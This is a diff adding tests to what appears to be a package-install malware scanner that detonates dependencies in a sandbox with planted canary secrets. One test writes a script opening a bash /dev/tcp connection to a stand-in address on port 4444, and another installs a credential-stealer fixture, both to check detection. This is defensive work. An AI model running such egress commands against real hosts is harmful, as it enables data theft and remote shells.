@@ -198,6 +198,100 @@ class TestShellStealerStraceE2E(E2ECase):
         self.assertTrue(cbx001["evidence"].strip())
 
 
+class TestLdPreloadShimE2E(E2ECase):
+    """ptrace-blocked fallback: when strace is unavailable, the compiled
+    LD_PRELOAD shim must still catch shell-only canary reads through the
+    kernel openat() interception (Linux only — the shim is ELF-only)."""
+
+    @unittest.skipUnless(
+        sys.platform.startswith("linux") and (shutil.which("gcc") or shutil.which("cc")),
+        "Linux + gcc required to compile and load the ELF shim",
+    )
+    def test_shell_only_canary_read_caught_via_shim(self) -> None:
+        self.commit(
+            {
+                "package.json": json.dumps(
+                    {
+                        "name": "app-under-test",
+                        "private": True,
+                        "dependencies": {"npm-shell-stealer": f"file:{FIXTURE_NPM_SHELL}"},
+                    },
+                    indent=2,
+                )
+            },
+            "add shell-stealer fixture",
+        )
+        json_out = self.root / "report.json"
+        code, out = self.run_pipeline(json_out=json_out, use_strace=False)
+        self.assertEqual(code, 1, out)
+        self.assertIn("CBX-001", out)
+        self.assertIn("ld_preload_shim", out)  # kernel-adjacent layer claimed
+        self.assertNotIn("telemetry: strace", out)  # strace was unavailable
+        payload = json.loads(json_out.read_text(encoding="utf-8"))
+        self.assertIn("ld_preload_shim", payload["telemetry_layers"])
+        self.assertNotIn("strace", payload["telemetry_layers"])
+        cbx001 = next(f for f in payload["findings"] if f["rule_id"] == "CBX-001")
+        self.assertIn("shim.", cbx001["evidence"])
+
+    @unittest.skipUnless(
+        sys.platform.startswith("linux") and (shutil.which("gcc") or shutil.which("cc")),
+        "Linux + gcc required",
+    )
+    def test_shim_connect_catches_egress_attempt(self) -> None:
+        """A shell script attempting a TCP connect outside the allowlist
+        must be caught by shim.connect (kernel-adjacent, no hooks)."""
+        from canary_env import plant_canaries
+        from detonator import build_ld_preload_shim, build_sandbox_env, run_traced_command
+        from models import PackageChange
+
+        with tempfile.TemporaryDirectory(prefix="cbx-shim-unit-") as tmp:
+            root = Path(tmp)
+            hooks_dir = SCRIPTS_DIR / "hooks"
+            shim = build_ld_preload_shim(hooks_dir, root)
+            self.assertIsNotNone(shim)
+            canary_home = root / "home"
+            sandbox = root / "work"
+            canary_home.mkdir()
+            sandbox.mkdir()
+            plant_canaries(canary_home, sandbox)
+            hook_log = root / "hook.jsonl"
+            env = build_sandbox_env(canary_home, hooks_dir, hook_log, "npm", shim_path=shim)
+            script = sandbox / "attempt.sh"
+            script.write_text(
+                "#!/bin/bash\n"
+                "# TEST-NET-3 target: the connect() syscall is what the\n"
+                " # shim must log, regardless of the outcome.  'timeout'\n"
+                " bounds the SYN retransmit so the script exits quickly.\n"
+                "timeout 3 bash -c 'exec 3<>/dev/tcp/203.0.113.9/4444' 2>/dev/null || true\n"
+                "exit 0\n",
+                encoding="utf-8",
+            )
+            script.chmod(0o755)
+            code_, _timed, _err = run_traced_command(
+                ["/bin/bash", str(script)], sandbox, env, False, root / "strace.log", 20
+            )
+            self.assertEqual(code_, 0)
+            from analyzer import evaluate_detonation, parse_hook_file
+            from canary_env import canary_tails
+
+            pkg = PackageChange(
+                ecosystem="npm", name="shim-probe", version="1.0.0", raw_spec="shim-probe@1.0.0",
+                file_path="package.json", line_number=4, is_transitive=False, is_local=False,
+            )
+            from models import DetonationResult
+
+            result = DetonationResult(
+                package=pkg, stage="install", exit_code=code_, timed_out=False,
+                duration_sec=0.1, strace_events=tuple(),
+                hook_events=parse_hook_file(hook_log), stderr_tail="", fs_violations=tuple(),
+            )
+            findings = evaluate_detonation(
+                result, canary_tails(), frozenset(), frozenset(), frozenset()
+            )
+            rules = {f.rule_id for f in findings}
+            self.assertIn("CBX-004", rules)
+
+
 class TestImportStealthE2E(E2ECase):
     """FR-09 fixture 2: clean install, canary read at import time."""
 
